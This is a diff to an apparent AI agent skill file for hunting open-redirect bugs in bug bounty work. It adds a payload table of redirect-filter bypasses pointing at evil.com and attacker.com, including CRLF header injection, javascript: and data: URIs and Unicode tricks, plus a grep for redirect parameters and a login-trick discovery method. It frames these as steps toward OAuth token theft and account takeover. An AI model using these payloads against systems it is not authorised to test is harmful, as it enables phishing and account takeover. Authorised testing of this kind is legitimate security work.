@@ -1,7 +1,7 @@
 ---
 name: hunt-open-redirect
 description: Hunt Open Redirect — all types including low-impact, chained to OAuth token theft → ATO, phishing chains. URL parameter manipulation, JavaScript redirect, meta refresh, header injection. Use when hunting redirect bugs or building ATO chains.
-sources: hackerone_public
+sources: hackerone_public, github
 ---
 
 # HUNT-OPEN-REDIRECT — Open Redirect
@@ -52,16 +52,28 @@ Open redirect alone is Low. Chained to OAuth = Critical (ATO).
 |-----------|---------|
 | Basic | `https://evil.com` |
 | Protocol relative | `//evil.com` |
+| Bare `https:` | `https:evil.com` (no slashes) |
 | Backslash bypass | `/\\evil.com` |
+| Mixed slash | `\/\/evil.com/` or `/\/evil.com/` |
 | At-sign confusion | `https://target.com@evil.com` |
+| At-sign URL-encoded | `https://target.com%40evil.com` |
 | Double slash | `//evil.com/%2F..` |
 | URL encoding | `%2Fevil.com` |
 | Null byte | `evil.com%00target.com` |
+| Parameter pollution | `?next=target.com&next=evil.com` |
+| Folder as domain | `/folder/www.evil.com` |
+| Query confusion | `?redir=target.com?evil.com` |
+| Fragment anchor | `?redir=target.com%23evil.com` |
+| Unicode fullwidth dot | `evil%E3%80%82com` |
+| Unicode homoglyph | `http://ⓔⓥⓘⓛ.ⓒⓞⓜ` |
+| Degree symbol | `?redir=target.com/°evil.com` |
+| Split Unicode norm | `https://evil.c℀.example.com` |
 | Whitespace | `evil.com%09` or `%20` |
+| CRLF CR bypass | `?redir=/%0d/evil.com` |
 | CRLF in URL | `evil.com%0d%0aLocation: https://attacker.com` |
 | JavaScript URI | `javascript:window.location='https://evil.com'` |
 | Data URI | `data:text/html,<script>window.location='https://evil.com'</script>` |
-| Subdomain | `https://target.com.evil.com` |
+| Subdomain whitelist | `https://target.com.evil.com` |
 | Fragment | `https://evil.com#.target.com` |
 
 ---
@@ -77,6 +89,14 @@ wc -l $RECON_BASE/$TARGET/redirect-candidates.txt
 # Less common param names
 grep -E "(\?|&)(return|next|dest|go|forward|location|to|jump|target|out|link|logout)" \
   $RECON_BASE/$TARGET/urls.txt >> $RECON_BASE/$TARGET/redirect-candidates.txt
+
+# Hidden redirect discovery via login trick:
+# 1. Register and log in as a user
+# 2. Copy the profile page URL (e.g. /accounts/profile)
+# 3. Logout, clear cookies, go to homepage
+# 4. Paste the profile URL in the address bar
+# 5. After being redirected to login, check for redirect params (next, retUrl, etc.)
+# 6. Test those params with an external domain
 ```
 
 ### Phase 2 — Basic Test
